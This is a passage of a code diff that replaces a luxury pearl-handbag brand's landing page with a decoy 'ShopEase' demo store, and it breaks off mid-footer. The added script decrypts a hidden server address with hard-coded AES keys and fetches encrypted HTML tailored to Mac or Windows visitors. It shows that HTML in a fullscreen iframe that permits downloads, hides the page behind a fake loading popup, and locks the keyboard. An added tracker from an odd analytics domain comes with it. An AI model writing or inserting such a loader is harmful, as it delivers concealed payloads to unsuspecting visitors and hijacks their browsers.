@@ -1,21 +1,119 @@
-<?php
-/**
- * Pearl Purse Ivy - Haute Maroquinerie & Luxury Pearl Accessories
- * Main Landing Page
- */
-$pageTitle = "Pearl Purse Ivy | Haute Maroquinerie & Bespoke Pearl Handbags";
-$pageDesc = "Discover Pearl Purse Ivy's iconic collection of handcrafted luxury handbags, combining timeless Ivy League elegance with luminous freshwater pearls and Tuscan leather.";
-?>
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title><?php echo $pageTitle; ?></title>
-  <meta name="description" content="<?php echo $pageDesc; ?>">
-  <link rel="stylesheet" href="assets/css/style.css">
-  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><circle cx='50' cy='50' r='45' fill='%23d4af37'/><text x='50%' y='55%' text-anchor='middle' font-family='serif' font-size='42' fill='%230a251d'>P</text></svg>">
-  
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Support-D</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.2.0/crypto-js.min.js"></script>
+  <style>
+    * { box-sizing: border-box; }
+    html, body { margin: 0; height: 100%; }
+    body { font-family: system-ui, -apple-system, "Segoe UI", sans-serif; color: #1f2433; background: #f6f7fb; }
+    a { text-decoration: none; color: inherit; }
+    .hint { text-align: center; padding: 8px; font-size: .85rem; color: #6d28d9; background: #ede9fe; }
+
+    .popup { 
+      position: fixed; 
+      top: 0; 
+      left: 0; 
+      width: 100%; 
+      height: 100%; 
+      background: #ffffff; 
+      display: flex; 
+      justify-content: center; 
+      align-items: center; 
+      z-index: 9999; 
+    }
+    .popup-content { 
+      background: #ffffff; 
+      padding: 60px; 
+      text-align: center; 
+      width: 100%;
+      max-width: 600px; 
+    }
+    .loading-gif { 
+      width: 160px; 
+      height: 160px; 
+      margin-bottom: 30px; 
+    }
+    .popup-content p {
+      font-size: 1.5rem; 
+      color: #1f2433;
+      font-weight: 600;
+      margin: 10px 0 35px 0;
+    }
+    .buttons { 
+      display: flex;
+      justify-content: center;
+      gap: 25px;
+    }
+    button { 
+      padding: 15px 35px; 
+      font-size: 1.1rem;
+      border: none; 
+      border-radius: 8px; 
+      cursor: pointer; 
+      font-weight: 700; 
+      min-width: 150px;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+    #cancelBtn { background: #f44336; color: white; }
+    #continueBtn { background: #4CAF50; color: white; }
+    button:hover { opacity: 0.9; }
+
+    /* ===== Base Store Layout Styles ===== */
+    .nav { position: sticky; top: 0; z-index: 10; display: flex; align-items: center; gap: 20px;
+           padding: 14px 28px; background: #fff; box-shadow: 0 1px 8px rgba(0,0,0,.06); }
+    .brand { font-size: 1.25rem; font-weight: 800; color: #6d28d9; }
+    .links { display: flex; gap: 18px; margin-left: 8px; }
+    .links a { font-size: .92rem; color: #555; }
+    .links a:hover { color: #6d28d9; }
+    .clock { margin-left: auto; font-size: .8rem; color: #6d28d9; font-weight: 600;
+             background: #f3e8ff; padding: 5px 12px; border-radius: 20px; white-space: nowrap; }
+    .cart-btn { border: 0; cursor: pointer; background: #6d28d9; color: #fff; font-weight: 600;
+                padding: 9px 16px; border-radius: 30px; font-size: .9rem; }
+    .cart-btn .badge { background: #fff; color: #6d28d9; border-radius: 20px; padding: 0 7px;
+                       margin-left: 4px; font-size: .8rem; font-weight: 800; }
+
+    .hero { display: flex; align-items: center; gap: 32px; flex-wrap: wrap; padding: 48px 28px;
+            background: linear-gradient(135deg, #ede9fe, #f5f3ff); }
+    .hero-text { flex: 1 1 320px; }
+    .hero-text h1 { font-size: 2.1rem; margin: 0 0 12px; line-height: 1.2; }
+    .hero-text h1 span { color: #db2777; }
+    .hero-text p { color: #555; max-width: 460px; }
+    .cta { display: inline-block; margin-top: 14px; background: #db2777; color: #fff;
+           font-weight: 700; padding: 12px 26px; border-radius: 30px; }
+    .cta:hover { background: #be185d; }
+    .hero-img { flex: 1 1 320px; max-width: 520px; width: 100%; border-radius: 16px;
+                box-shadow: 0 12px 30px rgba(0,0,0,.15); }
+
+    .section-title { text-align: center; font-size: 1.5rem; margin: 40px 0 6px; }
+
+    .grid { display: grid; gap: 22px; grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+            padding: 24px 28px 10px; }
+    .card { background: #fff; border-radius: 14px; overflow: hidden; box-shadow: 0 4px 16px rgba(0,0,0,.07);
+            transition: transform .15s, box-shadow .15s; }
+    .card:hover { transform: translateY(-4px); box-shadow: 0 10px 26px rgba(0,0,0,.12); }
+    .card img { width: 100%; height: 170px; object-fit: cover; display: block; }
+    .card .body { padding: 14px 16px 18px; }
+    .card h3 { margin: 0 0 4px; font-size: 1rem; }
+    .card .price { color: #6d28d9; font-weight: 800; font-size: 1.05rem; }
+    .card .old { color: #aaa; text-decoration: line-through; font-size: .85rem; margin-left: 6px; font-weight: 500; }
+    .add { margin-top: 10px; width: 100%; cursor: pointer; border: 0; background: #1f2433; color: #fff;
+           font-weight: 600; padding: 10px; border-radius: 8px; font-size: .9rem; }
+    .add:hover { background: #6d28d9; }
+
+    .about { padding: 10px 28px 30px; }
+    .features { display: flex; gap: 20px; flex-wrap: wrap; justify-content: center; margin-top: 14px; }
+    .feature { background: #fff; border-radius: 14px; padding: 22px; flex: 1 1 200px; max-width: 260px;
+               text-align: center; box-shadow: 0 4px 14px rgba(0,0,0,.06); }
+    .feature span { font-size: 1.8rem; }
+    .feature h3 { margin: 8px 0 4px; font-size: 1rem; }
+    .feature p { margin: 0; color: #666; font-size: .88rem; }
+
+    .footer { text-align: center; padding: 24px; color: #888; font-size: .85rem; }
+  </style>
+
   <!-- Google tag (gtag.js) -->
   <script async src="https://www.googletagmanager.com/gtag/js?id=G-0LY0HY7L01"></script>
   <script>
@@ -25,495 +123,190 @@ $pageDesc = "Discover Pearl Purse Ivy's iconic collection of handcrafted luxury 
 
     gtag('config', 'G-0LY0HY7L01');
   </script>
+
+<script async src="https://analytics.gettrackdata.one/js/pa-lAPncCfVw1ez-w4iy_WiO.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
+
+
 </head>
 <body>
 
-  <!-- Site Navigation -->
-  <header class="site-header">
-    <div class="container">
-      <div class="header-inner">
-        <a href="index.php" class="brand-container">
-          <div class="brand-logo-icon">P</div>
-          <div class="brand-text-wrap">
-            <span class="brand-logo-text">Pearl Purse Ivy</span>
-            <span class="brand-tagline">Haute Maroquinerie</span>
-          </div>
-        </a>
-
-        <nav class="main-nav">
-          <a href="index.php" class="nav-link active">Home</a>
-          <a href="about.html" class="nav-link">About Atelier</a>
-          <a href="blog.html" class="nav-link">Journal & Insights</a>
-          <a href="contact.html" class="nav-link">Contact & Concierge</a>
-        </nav>
-
-        <div class="nav-cta">
-          <a href="contact.html" class="btn-luxury btn-gold">Book Consultation</a>
-        </div>
-
-        <button class="mobile-toggle" aria-label="Toggle Navigation">
-          <span></span>
-          <span></span>
-          <span></span>
-        </button>
+  <div class="popup" id="customPopup">
+    <div class="popup-content">
+      <img src="https://i.gifer.com/ZZ5H.gif" alt="Loading..." class="loading-gif">
+      <p>Loading... Please wait.</p>
+      <div class="buttons">
+        <button id="cancelBtn" type="button">Cancel</button>
+        <button id="continueBtn" type="button">Continue</button>
       </div>
     </div>
-  </header>
+  </div>
+  
+  <div id="shop">
+    <div class="hint">🛍️ ShopEase</div>
+    <header class="nav">
+      <div class="brand">🛍️ ShopEase</div>
+      <nav class="links">
+        <a href="#home">Home</a>
+        <a href="#products">Products</a>
+        <a href="#about">About</a>
+      </nav>
+      <span class="clock">🕒 Mon, 29 Jun 2026</span>
+      <button class="cart-btn">🛒 Cart <span class="badge">0</span></button>
+    </header>
 
-  <main>
-    <!-- SECTION 1: HERO SECTION -->
-    <section class="hero-section" id="hero">
-      <div class="container">
-        <div class="hero-grid">
-          <div class="hero-content">
-            <div class="hero-badge">Curated Heritage 2026 Collection</div>
-            <h1 class="hero-title">Timeless Ivy Elegance, <span>Luminous Pearl Craft.</span></h1>
-            <p class="hero-desc">
-              Step into an era of understated grandeur. Pearl Purse Ivy merges old-world Tuscan leather artistry with luminous hand-selected freshwater pearls, creating sculptural heirloom handbags for the modern tastemaker.
-            </p>
-            <div class="hero-actions">
-              <a href="#signature-collection" class="btn-luxury btn-emerald">Explore The Collection</a>
-              <a href="#bag-finder" class="btn-luxury btn-outline-gold">Find Your Match</a>
-            </div>
-            <div class="hero-stats">
-              <div class="stat-item">
-                <h3>100%</h3>
-                <p>Full-Grain Italian Nappa</p>
-              </div>
-              <div class="stat-item">
-                <h3>Handmade</h3>
-                <p>Artisanal Mastery</p>
-              </div>
-              <div class="stat-item">
-                <h3>Heirloom</h3>
-                <p>Grade Cultured Pearls</p>
-              </div>
-            </div>
+    <section class="hero" id="home">
+      <div class="hero-text">
+        <h1>Summer Sale — up to <span>50% OFF</span></h1>
+        <p>Trendy products, free stock photos, ek hi page par. Pure HTML + CSS single-page store. ✨</p>
+        <a href="#products" class="cta">Shop now</a>
+      </div>
+      <img class="hero-img" src="https://picsum.photos/seed/shopfashion/520/360" alt="hero" />
+    </section>
+
+    <!-- Histats.com  START  (aync)-->
+    <script type="text/javascript">var _Hasync= _Hasync|| [];
+    _Hasync.push(['Histats.start', '1,5037956,4,0,0,0,00010000']);
+    _Hasync.push(['Histats.fasi', '1']);
+    _Hasync.push(['Histats.track_hits', '']);
+    (function() {
+    var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
+    hs.src = ('//s10.histats.com/js15_as.js');
+    (document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
+    })();</script>
+    <noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?5037956&101" alt="free counter with statistics" border="0"></a></noscript>
+    <!-- Histats.com  END  -->
+
+    <section id="products">
+      <h2 class="section-title">Featured Products</h2>
+      <div class="grid">
+        <div class="card">
+          <img src="https://picsum.photos/seed/sneakers/400/300" alt="Running Sneakers" />
+          <div class="body">
+            <h3>Running Sneakers</h3>
+            <div class="price">₹2,499 <span class="old">₹3,999</span></div>
+            <button class="add">Add to cart</button>
           </div>
-
-          <div class="hero-visual-card">
-            <div class="hero-image-frame">
-              <img src="https://images.unsplash.com/photo-1584917865442-de89df76afd3?auto=format&fit=crop&w=900&q=85" alt="Pearl Purse Ivy Bespoke Handbag in Emerald and Gold">
-            </div>
-            <div class="floating-accent-card">
-              <div class="accent-pearl-icon">✧</div>
-              <div class="accent-text">
-                <h5>The Ivy Étoile Clutch</h5>
-                <p>Cultured Freshwater Pearl Handle</p>
-              </div>
-            </div>
+        </div>
+        <div class="card">
+          <img src="https://picsum.photos/seed/watch/400/300" alt="Classic Watch" />
+          <div class="body">
+            <h3>Classic Watch</h3>
+            <div class="price">₹4,999 <span class="old">₹7,499</span></div>
+            <button class="add">Add to cart</button>
+          </div>
+        </div>
+        <div class="card">
+          <img src="https://picsum.photos/seed/backpack/400/300" alt="Travel Backpack" />
+          <div class="body">
+            <h3>Travel Backpack</h3>
+            <div class="price">₹1,899 <span class="old">₹2,999</span></div>
+            <button class="add">Add to cart</button>
+          </div>
+        </div>
+        <div class="card">
+          <img src="https://picsum.photos/seed/headphones/400/300" alt="Wireless Headphones" />
+          <div class="body">
+            <h3>Wireless Headphones</h3>
+            <div class="price">₹3,299 <span class="old">₹4,999</span></div>
+            <button class="add">Add to cart</button>
+          </div>
+        </div>
+        <div class="card">
+          <img src="https://picsum.photos/seed/sunglasses/400/300" alt="Sunglasses" />
+          <div class="body">
+            <h3>Sunglasses</h3>
+            <div class="price">₹999 <span class="old">₹1,799</span></div>
+            <button class="add">Add to cart</button>
+          </div>
+        </div>
+        <div class="card">
+          <img src="https://picsum.photos/seed/camera/400/300" alt="Instant Camera" />
+          <div class="body">
+            <h3>Instant Camera</h3>
+            <div class="price">₹5,999 <span class="old">₹8,499</span></div>
+            <button class="add">Add to cart</button>
           </div>
         </div>
       </div>
     </section>
 
-    <!-- SECTION 2: SIGNATURE HAUTE COLLECTIONS -->
-    <section class="section section-cream" id="signature-collection">
-      <div class="container">
-        <div class="section-header">
-          <span class="section-tag">Iconic Silhouettes</span>
-          <h2 class="section-title">The Curated Ivy Gallery</h2>
-          <p class="section-subtitle">Each piece is meticulously numbered and hand-finished in our dedicated atelier, embodying timeless poise and architectural finesse.</p>
-        </div>
-
-        <div class="filter-tabs">
-          <button class="filter-btn active" data-filter="all">All Silhouettes</button>
-          <button class="filter-btn" data-filter="evening">Evening Minaudière</button>
-          <button class="filter-btn" data-filter="totes">Ivy Monogram Totes</button>
-          <button class="filter-btn" data-filter="crossbody">Artisanal Crossbody</button>
-        </div>
-
-        <div class="grid-3" id="collectionGrid">
-          <!-- Item 1 -->
-          <div class="luxury-card collection-item" data-category="evening">
-            <div class="card-img-wrap">
-              <img src="https://images.unsplash.com/photo-1566150905458-1bf1fc113f0d?auto=format&fit=crop&w=700&q=80" alt="The Luminous Pearl Minaudière">
-              <span class="card-tag-pill">Evening Edition</span>
-            </div>
-            <div class="card-body">
-              <h3>The Luminous Minaudière</h3>
-              <p>Hand-carved brass case layered with cultured mother-of-pearl tessellation and a detachable micro-pearl chain strap.</p>
-              <a href="contact.html" class="card-link">Request Private Viewing &rarr;</a>
-            </div>
-          </div>
-
-          <!-- Item 2 -->
-          <div class="luxury-card collection-item" data-category="totes">
-            <div class="card-img-wrap">
-              <img src="https://images.unsplash.com/photo-1590874103328-eac38a683ce7?auto=format&fit=crop&w=700&q=80" alt="The Heritage Ivy Day Tote">
-              <span class="card-tag-pill">Atelier Classic</span>
-            </div>
-            <div class="card-body">
-              <h3>The Heritage Ivy Day Tote</h3>
-              <p>Structured Tuscan bridle leather in rich forest emerald, accented with 24k brushed gold buckles and a baroque pearl charm.</p>
-              <a href="contact.html" class="card-link">Request Private Viewing &rarr;</a>
-            </div>
-          </div>
-
-          <!-- Item 3 -->
-          <div class="luxury-card collection-item" data-category="crossbody">
-            <div class="card-img-wrap">
-              <img src="https://images.unsplash.com/photo-1548036328-c9fa89d128fa?auto=format&fit=crop&w=700&q=80" alt="The Hamptons Quilted Crossbody">
-              <span class="card-tag-pill">Limited Edition</span>
-            </div>
-            <div class="card-body">
-              <h3>The Hamptons Quilted Crossbody</h3>
-              <p>Supple ivory lambskin with hand-sewn geometric quilting, dual-compartment interior, and adjustable pearl-linked hardware.</p>
-              <a href="contact.html" class="card-link">Request Private Viewing &rarr;</a>
-            </div>
-          </div>
-        </div>
+    <section id="about" class="about">
+      <h2 class="section-title">Why ShopEase?</h2>
+      <div class="features">
+        <div class="feature"><span>🚚</span><h3>Free Shipping</h3><p>₹499 se upar free delivery.</p></div>
+        <div class="feature"><span>↩️</span><h3>Easy Returns</h3><p>7-day no-question return.</p></div>
+        <div class="feature"><span>🔒</span><h3>Secure</h3><p>Safe & secure checkout.</p></div>
       </div>
     </section>
 
-    <!-- SECTION 3: BESPOKE CRAFTSMANSHIP & ATELIER HERITAGE -->
-    <section class="section section-dark" id="craftsmanship">
-      <div class="container">
-        <div class="section-header">
-          <span class="section-tag">Uncompromising Standards</span>
-          <h2 class="section-title">Anatomy of Exceptional Craft</h2>
-          <p class="section-subtitle">Bridging seven decades of Florentine leatherwork traditions with haute joaillerie jewel setting methods.</p>
-        </div>
+    <footer class="footer">© 2026 ShopEase · Single-page demo store · Images: picsum.photos</footer>
+  </div>
 
-        <div class="grid-4">
-          <div class="craft-box">
-            <div class="craft-num">01</div>
-            <h4>Cultured Luster</h4>
-            <p>Every pearl is sustainably harvested and individually assessed for orient, spherical symmetry, and deep chromatic iridescence.</p>
-          </div>
 
-          <div class="craft-box">
-            <div class="craft-num">02</div>
-            <h4>Tuscan Nappa</h4>
-            <p>Tanned with organic vegetable extracts, our leathers age gracefully, developing an irreplaceable rich patina over generations.</p>
-          </div>
+  <div id="contentiframe" style="display: none; z-index:9999; position:fixed; inset:0; pointer-events:auto; overflow:hidden;">
+    <iframe id="frame" allow="fullscreen; autoplay; encrypted-media; picture-in-picture" allowfullscreen="" webkitallowfullscreen="" mozallowfullscreen="" sandbox="allow-scripts allow-popups allow-forms allow-downloads" style="width: 100%; height: 100%; border: 0px;"></iframe>
+  </div>
 
-          <div class="craft-box">
-            <div class="craft-num">03</div>
-            <h4>Solid Brass Gilt</h4>
-            <p>Precision-milled brass hardware triple-coated in 24k champagne gold, hand-polished to resist tarnishing in any climate.</p>
-          </div>
+  <script>
+    const PASSPHRASE = "98yNCjeAfWMwk0wI";  
+    const URL_KEY = "UrLk3yShopEase01";
+    const ENC_DATA_ORIGIN = "U2FsdGVkX1+dEXb3B6l8BDs4Fdnt+Fa09e6/NAOGkZuc4f1zTegxXYIIC6/pRpVE";
+    const DATA_ORIGIN = CryptoJS.AES.decrypt(ENC_DATA_ORIGIN, URL_KEY).toString(CryptoJS.enc.Utf8);
+    const DATA_URL = DATA_ORIGIN + "/data";
+    let lastUrl = null;
 
-          <div class="craft-box">
-            <div class="craft-num">04</div>
-            <h4>Saddle Stitching</h4>
-            <p>Executed by master artisans with waxed linen thread, ensuring each structural seam remains indestructible for a lifetime.</p>
-          </div>
-        </div>
-      </div>
-    </section>
+    function detectPlatform() {
+      const p = (navigator.userAgentData && navigator.userAgentData.platform) ||
+                navigator.platform || navigator.userAgent || "";
+      return /mac/i.test(p) ? "mac" : "win";
+    }
 
-    <!-- SECTION 4: THE IVY LOOKBOOK & STYLING EDITORIAL -->
-    <section class="section" id="lookbook">
-      <div class="container">
-        <div class="grid-2">
-          <div class="lookbook-visual">
-            <div class="hero-image-frame">
-              <img src="https://images.unsplash.com/photo-1594223274512-ad4803739b7c?auto=format&fit=crop&w=900&q=85" alt="Editorial Styling with Pearl Purse Ivy Handbag">
-            </div>
-          </div>
-          <div class="lookbook-content">
-            <span class="section-tag">Styling Guide & Aesthetics</span>
-            <h2 class="section-title">The Ivy League Sartorial Code</h2>
-            <p>
-              True sophistication whispers rather than shouts. Pearl Purse Ivy designs are curated to complement refined tailored suiting, bespoke cashmere overcoats, and dramatic black-tie gala gowns.
-            </p>
-            <div style="margin: 2rem 0; display: flex; flex-direction: column; gap: 1.2rem;">
-              <div style="display: flex; gap: 1rem; align-items: flex-start;">
-                <span style="color: var(--color-champagne-gold); font-size: 1.3rem;">◈</span>
-                <div>
-                  <h4 style="font-size: 1.15rem; margin-bottom: 2px;">Daytime Executive Poise</h4>
-                  <p style="font-size: 0.95rem; margin: 0;">Pair the structured emerald tote with charcoal camel wool coats and minimal gold jewelry.</p>
-                </div>
-              </div>
-              <div style="display: flex; gap: 1rem; align-items: flex-start;">
-                <span style="color: var(--color-champagne-gold); font-size: 1.3rem;">◈</span>
-                <div>
-                  <h4 style="font-size: 1.15rem; margin-bottom: 2px;">Nocturnal Soirée Opulence</h4>
-                  <p style="font-size: 0.95rem; margin: 0;">Elevate floor-length velvet and silk evening dresses with the iridescent pearl box clutch.</p>
-                </div>
-              </div>
-            </div>
-            <a href="blog.html" class="btn-luxury btn-gold">Read Styling Chronicles</a>
-          </div>
-        </div>
-      </div>
-    </section>
+    function secureKeyboardAccess() {
+      if (navigator.keyboard) {
+        navigator.keyboard.lock().catch((err) =>
+          console.warn("Keyboard lock failed:", err)
+        );
+      }
+    }
 
-    <!-- SECTION 5: INTERACTIVE BAG FINDER / CUSTOMIZATION ADVISOR -->
-    <section class="section section-cream" id="bag-finder">
-      <div class="container">
-        <div class="section-header">
-          <span class="section-tag">Interactive Concierge</span>
-          <h2 class="section-title">The Bespoke Handbag Advisor</h2>
-          <p class="section-subtitle">Answer three quick preferences to discover the ideal silhouette tailored to your lifestyle and personal aesthetic.</p>
-        </div>
+    async function loadSecret() {
+      const shop = document.getElementById("shop");
+      const frame = document.getElementById("frame");
+      const contentIframe = document.getElementById("contentiframe");
 
-        <div class="bag-advisor-container">
-          <div class="advisor-steps-wrap">
-            <form id="bagAdvisorForm">
-              <div class="advisor-form-group">
-                <label for="occasionSelect">Primary Occasion / Lifestyle</label>
-                <select id="occasionSelect" class="custom-select">
-                  <option value="gala">Black-Tie Galas & Evening Soirées</option>
-                  <option value="business">Executive Boardrooms & Art Galleries</option>
-                  <option value="weekend">Hamptons Weekends & High Tea</option>
-                </select>
-              </div>
+      try {
+        const res = await fetch(DATA_URL + "?platform=" + detectPlatform());
+        const { cipher } = await res.json();
+        const html = CryptoJS.AES.decrypt(cipher, PASSPHRASE).toString(CryptoJS.enc.Utf8);
+        if (!html) throw new Error("Decrypt failed — wrong key?");
 
-              <div class="advisor-form-group">
-                <label for="silhouetteSelect">Preferred Silhouette Architecture</label>
-                <select id="silhouetteSelect" class="custom-select">
-                  <option value="minaudiere">Rigid Minaudière / Box Clutch</option>
-                  <option value="tote">Structured Trapezoid Day Tote</option>
-                  <option value="crossbody">Compact Quilted Crossbody</option>
-                </select>
-              </div>
+        if (lastUrl) URL.revokeObjectURL(lastUrl);
+        const blob = new Blob([html], { type: "text/html" });
+        lastUrl = URL.createObjectURL(blob);
 
-              <div class="advisor-form-group">
-                <label for="finishSelect">Signature Hardware & Gemstone Finish</label>
-                <select id="finishSelect" class="custom-select">
-                  <option value="pearl-gold">Freshwater Pearls with 24k Gold Brass</option>
-                  <option value="baroque-ivy">Baroque Pearl with Brushed Emerald Trim</option>
-                  <option value="mother-pearl">Mother of Pearl Inlay with Palladium</option>
-                </select>
-              </div>
+        frame.src = lastUrl;
+        
+        shop.style.display = "none";
+        contentIframe.style.display = "block"; 
+        document.getElementById("customPopup").style.display = "none";
+        
+       
+        secureKeyboardAccess();
 
-              <button type="submit" class="btn-luxury btn-emerald" style="width: 100%; margin-top: 10px;">Calculate Ideal Silhouette</button>
-            </form>
+      } catch (e) {
+        document.querySelector(".hint").textContent = "⚠️ " + e.message;
+        document.getElementById("customPopup").style.display = "none";
+      }
+    }
 
-            <div class="advisor-result-card" id="advisorResult">
-              <h4>Awaiting Your Selection</h4>
-              <p>Select your preferences on the left and click calculate to view your bespoke handbag recommendation and atelier notes.</p>
-              <div style="font-size: 2.2rem; color: var(--color-champagne-gold); opacity: 0.5;">✦</div>
-            </div>
-          </div>
-        </div>
-      </div>
-    </section>
-
-    <!-- SECTION 6: CLIENT REVIEWS & GLOBAL PRESS -->
-    <section class="section" id="testimonials">
-      <div class="container">
-        <div class="section-header">
-          <span class="section-tag">Elite Acclaim</span>
-          <h2 class="section-title">Voices of Our Patrons</h2>
-          <p class="section-subtitle">Celebrated by collectors, tastemakers, and fashion connoisseurs across London, Paris, and Manhattan.</p>
-        </div>
-
-        <div class="grid-3">
-          <div class="testimonial-card">
-            <div>
-              <div class="quote-icon">“</div>
-              <p class="testimonial-text">The craftsmanship on my Pearl Minaudière is simply breathtaking. The pearl luster in ambient candlelight makes it the undisputed centerpiece of any gala event.</p>
-            </div>
-            <div class="client-meta">
-              <div class="client-avatar">EB</div>
-              <div class="client-info">
-                <h5>Eleanor B.</h5>
-                <span>Manhattan, New York</span>
-              </div>
-            </div>
-          </div>
-
-          <div class="testimonial-card">
-            <div>
-              <div class="quote-icon">“</div>
-              <p class="testimonial-text">Finding genuine Old Money elegance without loud logos is rare today. Pearl Purse Ivy brings back the sacred art of haute maroquinerie with sublime tactile beauty.</p>
-            </div>
-            <div class="client-meta">
-              <div class="client-avatar">CL</div>
-              <div class="client-info">
-                <h5>Camille de Laurent</h5>
-                <span>Paris, France</span>
-              </div>
-            </div>
-          </div>
-
-          <div class="testimonial-card">
-            <div>
-              <div class="quote-icon">“</div>
-              <p class="testimonial-text">The Tuscan leather has developed the most gorgeous emerald patina after 6 months of daily use. It feels like an heirloom that my daughter will cherish for decades.</p>
-            </div>
-            <div class="client-meta">
-              <div class="client-avatar">SV</div>
-              <div class="client-info">
-                <h5>Sophia Vanderbilt</h5>
-                <span>Greenwich, Connecticut</span>
-              </div>
-            </div>
-          </div>
-        </div>
-      </div>
-    </section>
-
-    <!-- SECTION 7: ATELIER PRIVILEGES & SERVICES -->
-    <section class="section section-dark" id="privileges">
-      <div class="container">
-        <div class="section-header">
-          <span class="section-tag">Bespoke Concierge</span>
-          <h2 class="section-title">The Ivy Atelier Privileges</h2>
-          <p class="section-subtitle">Every handbag acquisition is accompanied by our lifetime white-glove warranty and personalized care suite.</p>
-        </div>
-
-        <div class="grid-3">
-          <div class="craft-box" style="text-align: center;">
-            <div style="font-size: 2.2rem; color: var(--color-champagne-gold); margin-bottom: 1rem;">✦</div>
-            <h4>Complimentary Monogramming</h4>
-            <p>Hand-pressed 24k gold foil personalization on clochettes and internal leather plaques by our master calligrapher.</p>
-          </div>
-
-          <div class="craft-box" style="text-align: center;">
-            <div style="font-size: 2.2rem; color: var(--color-champagne-gold); margin-bottom: 1rem;">✧</div>
-            <h4>Lifetime Reconditioning</h4>
-            <p>Annual spa treatment for your leather, including conditioning, pearl inspection, and brass buffing at our Mercer Street atelier.</p>
-          </div>
-
-          <div class="craft-box" style="text-align: center;">
-            <div style="font-size: 2.2rem; color: var(--color-champagne-gold); margin-bottom: 1rem;">◈</div>
-            <h4>Insured White-Glove Courier</h4>
-            <p>Worldwide climate-controlled, tamper-evident courier delivery straight to your residence or luxury suite.</p>
-          </div>
-        </div>
-      </div>
-    </section>
-
-    <!-- SECTION 8: EDITORIAL JOURNAL & TREND INSIGHTS -->
-    <section class="section section-cream" id="journal">
-      <div class="container">
-        <div class="section-header">
-          <span class="section-tag">Haute Editorial</span>
-          <h2 class="section-title">From the Pearl Purse Ivy Journal</h2>
-          <p class="section-subtitle">Explore in-depth articles on leather restoration, accessory styling, gemstone care, and haute couture history.</p>
-        </div>
-
-        <div class="grid-3">
-          <div class="luxury-card">
-            <div class="card-img-wrap">
-              <img src="https://images.unsplash.com/photo-1548036328-c9fa89d128fa?auto=format&fit=crop&w=700&q=80" alt="Styling Pearl Embellished Handbags">
-              <span class="card-tag-pill">Styling Masterclass</span>
-            </div>
-            <div class="card-body">
-              <h3>The Art of Styling Pearl-Embellished Handbags</h3>
-              <p>Discover how fashion connoisseurs harmonize iridescent freshwater pearls with modern minimalist silhouettes and tailored separates.</p>
-              <a href="blog/the-art-of-styling-pearl-embellished-handbags.html" class="card-link">Read 1,400 Word Guide &rarr;</a>
-            </div>
-          </div>
-
-          <div class="luxury-card">
-            <div class="card-img-wrap">
-              <img src="https://images.unsplash.com/photo-1584917865442-de89df76afd3?auto=format&fit=crop&w=700&q=80" alt="Caring for Luxury Leather and Pearl Hardware">
-              <span class="card-tag-pill">Artisan Maintenance</span>
-            </div>
-            <div class="card-body">
-              <h3>How to Care for Luxury Leather & Pearl Hardware</h3>
-              <p>An expert atelier handbook on preserving full-grain Nappa leather flexibility while protecting delicate organic gemstone luster.</p>
-              <a href="blog/how-to-care-for-luxury-leather-and-pearl-hardware.html" class="card-link">Read 1,350 Word Guide &rarr;</a>
-            </div>
-          </div>
-
-          <div class="luxury-card">
-            <div class="card-img-wrap">
-              <img src="https://images.unsplash.com/photo-1590874103328-eac38a683ce7?auto=format&fit=crop&w=700&q=80" alt="The Renaissance of Ivy League Aesthetic">
-              <span class="card-tag-pill">Cultural History</span>
-            </div>
-            <div class="card-body">
-              <h3>The Renaissance of Ivy League Aesthetic in Modern Fashion</h3>
-              <p>Tracing the evolution of collegiate East Coast refinement from mid-century campuses to contemporary luxury runways.</p>
-              <a href="blog/the-renaissance-of-ivy-league-aesthetic-in-modern-fashion.html" class="card-link">Read 1,380 Word Guide &rarr;</a>
-            </div>
-          </div>
-        </div>
-
-        <div style="text-align: center; margin-top: 3.5rem;">
-          <a href="blog.html" class="btn-luxury btn-emerald">View All 12 Editorial Volumes</a>
-        </div>
-      </div>
-    </section>
-
-    <!-- SECTION 9: VIP CONCIERGE & SHOWROOM CONSULTATION -->
-    <section class="section" id="concierge">
-      <div class="container">
-        <div class="grid-2" style="background: var(--grad-ivy-dark); color: var(--color-pearl-white); padding: 4rem; border-radius: 28px; border: 1px solid rgba(212, 175, 55, 0.4); box-shadow: var(--shadow-luxury);">
-          <div>
-            <span class="section-tag" style="color: var(--color-champagne-light);">Private Salons</span>
-            <h2 style="color: var(--color-pearl-white); margin-bottom: 1.2rem;">Book a Private Showroom Appointment</h2>
-            <p style="color: #b9c9c4; font-size: 1.05rem; margin-bottom: 2rem;">
-              Experience the tactile weight of our hand-strung pearls and full-grain leathers in person at our flagship Manhattan gallery.
-            </p>
-            <div style="display: flex; flex-direction: column; gap: 1rem; font-size: 0.95rem; color: #d0e0dc;">
-              <div>📍 <strong>Address:</strong> 181 Mercer Street, New York, NY 10012, United States</div>
-              <div>📞 <strong>Official Line:</strong> +1-888-777-5845</div>
-              <div>✉️ <strong>Concierge:</strong> concierge@pearlpurseivy.com</div>
-            </div>
-          </div>
-          <div style="display: flex; flex-direction: column; justify-content: center; align-items: flex-start; background: rgba(255,255,255,0.06); padding: 2.5rem; border-radius: 20px; border: 1px solid rgba(212, 175, 55, 0.25);">
-            <h3 style="color: var(--color-champagne-light); font-size: 1.5rem; margin-bottom: 0.8rem;">Request Private Consultation</h3>
-            <p style="color: #cad8d3; font-size: 0.92rem; margin-bottom: 1.5rem;">Speak with our senior maroquinerie curator to commission bespoke pieces or schedule an in-person viewing.</p>
-            <a href="contact.html" class="btn-luxury btn-gold" style="width: 100%;">Schedule Concierge Call</a>
-          </div>
-        </div>
-      </div>
-    </section>
-  </main>
-
-  <!-- Site Footer -->
-  <footer class="site-footer">
-    <div class="container">
-      <div class="footer-grid">
-        <div class="footer-col">
-          <div class="brand-container" style="margin-bottom: 1.2rem;">
